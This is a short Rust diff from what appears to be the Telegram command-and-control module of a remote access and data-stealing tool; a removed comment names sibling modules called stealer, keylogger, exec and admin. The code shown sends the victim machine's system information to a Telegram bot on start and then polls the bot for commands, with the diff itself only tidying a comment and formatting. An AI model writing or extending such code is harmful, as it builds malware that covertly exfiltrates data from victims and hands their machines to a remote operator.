@@ -1,8 +1,6 @@
 pub mod api;
 pub mod handler;
 
-// BUGFIX #2: was no re-export — `crate::telegram::send_message` was undefined
-//   in admin/exec/stealer/keylogger. now re-exported from api.
 pub use api::{send_message, send_file, escape_html};
 
 use reqwest::blocking::Client;
@@ -22,7 +20,10 @@ pub fn poll_bot() {
     let _ = send_message(&client, &get_system_info());
 
     loop {
-        let req = client.get(&url).query(&[("offset", last_update.to_string()), ("timeout", "10".to_string())]);
+        let req = client.get(&url).query(&[
+            ("offset", last_update.to_string()),
+            ("timeout", "10".to_string()),
+        ]);
         if let Ok(resp) = req.send() {
             if let Ok(json) = resp.json::<Value>() {
                 if let Some(result) = json["result"].as_array() {
